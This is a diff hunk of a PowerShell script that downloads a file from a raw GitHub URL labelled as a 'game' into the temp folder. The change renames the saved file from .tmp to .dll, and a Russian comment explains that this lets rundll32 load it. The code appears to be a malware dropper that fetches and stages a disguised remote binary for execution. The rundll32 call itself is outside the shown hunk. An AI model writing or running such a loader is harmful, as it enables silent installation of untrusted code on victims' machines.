@@ -2,7 +2,7 @@ $ErrorActionPreference = "Stop"
 
 $GameUrl = "https://raw.githubusercontent.com/workiszxc/testz/refs/heads/main/e1090ed9-44f0-4a4a-b228-e41aa7662bd4.tmp"
 # Важно: сохраняем файл с расширением .dll, чтобы rundll32 корректно его воспринял
-$TempFile = Join-Path ([IO.Path]::GetTempPath()) "e1090ed9-44f0-4a4a-b228-e41aa7662bd4.tmp"
+$TempFile = Join-Path ([IO.Path]::GetTempPath()) "e1090ed9-44f0-4a4a-b228-e41aa7662bd4.dll"
 
 Invoke-WebRequest -Uri $GameUrl -OutFile $TempFile -UseBasicParsing
 
